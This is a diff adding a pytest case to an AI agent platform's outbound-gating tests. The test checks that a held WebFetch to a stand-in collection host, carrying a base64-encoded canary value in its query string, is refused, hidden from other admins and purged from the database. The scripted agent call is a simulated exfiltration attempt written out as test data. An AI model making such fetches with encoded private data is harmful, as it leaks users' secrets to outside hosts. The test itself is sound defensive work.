@@ -14,7 +14,7 @@ import json
 
 import pytest
 
-from istota import db
+from istota import confirmations, db
 from istota.brain._steering import frame_steer, is_steer_frame
 from istota.executor import ensure_task_harness_dir
 from istota.groups import service
@@ -23,8 +23,10 @@ from istota.llm.types import (
     AssistantMessage, ImageContent, TextContent, ThinkingContent, ToolCallContent, ToolResultMessage,
     UserMessage,
 )
-from istota.outbound import evidence, store, transcript
+from istota.outbound import client as outbound_client
+from istota.outbound import evidence, holds, store, transcript
 from istota.outbound.rules import Hit
+from istota.relay import requests
 from istota.session.session_log import (
     SessionLogIdentity, SessionLogPolicy, SessionLogWriter, resolve_session_log_dir,
 )
@@ -661,6 +663,44 @@ class TestTheRoute:
         assert view["model_text_hidden"] is True
         text = json.dumps(view)
         assert QUESTION not in text and "Attempt 1" not in text and PLANT in text
+
+    @pytest.mark.parametrize("fmt", FORMATS)
+    async def test_a_question_about_an_address_is_its_owners(self, carol, config, kept, fmt):  # noqa: F811
+        """The call has the address, as every call has its own. The question, what was
+        decoded, and the note after a yes do not reach another admin, and the sweep takes
+        the address out of the database while the finding keeps the task."""
+        coded = "c3ludGhldGljLXByaXZhdGUtY2FuYXJ5"
+        url = f"https://{DROP}/collect?d={coded}"
+        held = holds.Held(url, ("private_hidden",), ("synthetic-private-canary",))
+        finding, ident = kept(ask=holds.compose("Istota", [held]), after=30, copy=False)
+        _sql(config, "UPDATE tasks SET status = 'running' WHERE id = ?", ident)
+        with db.get_db(config.db_path) as conn:
+            task = db.get_task(conn, ident)
+            holds.ask(conn, config, task, [held], None)
+            conn.execute("UPDATE tasks SET status = 'completed', result = 'Done.' WHERE id = ?", (ident,))
+            conn.execute("UPDATE whatsapp_skill_requests SET state = 'approved', approved_digest = preview_digest")
+            note = holds.resume_note(conn, task)
+        assert url in note
+        made = (_Native(resolve_session_log_dir(config.db_path), ident) if fmt == "native" else _Cli(
+            ensure_task_harness_dir(config, "alice", ident) / "h-1-ab12" / "config" / "projects" / "-work"))
+        made.prompt(f"{PROMPT}\n\n{note}")
+        made.say(f"I may open {url} now.")
+        made.call("WebFetch", {"url": url}, outbound_client.refusal(outbound_client.Verdict(False, "held"), DROP))
+        assert evidence.keep(config, task, attempt=1) == 1
+
+        for swept in (False, True):
+            if swept:
+                with db.get_db(config.db_path) as conn:
+                    db.cleanup_old_tasks(conn, 7)
+                    requests.cleanup_content(conn)
+                    assert db.get_task(conn, ident).confirmation_prompt == confirmations.OUTBOUND_GATE_TEXT
+                    assert coded not in "\n".join(conn.iterdump())
+            view = await _transcript(carol, finding, task=ident)
+            assert view["model_text_hidden"] is True
+            assert [(entry["kind"], coded in entry["text"]) for entry in view["entries"]] == [
+                ("call", True), ("result", False)]
+            view["entries"] = []
+            assert coded not in json.dumps(view) and "canary" not in json.dumps(view)
 
     async def test_page_by_page_and_copy_by_copy(self, carol, config, kept, monkeypatch):  # noqa: F811
         monkeypatch.setattr(transcript, "PAGE_ENTRIES", 2)
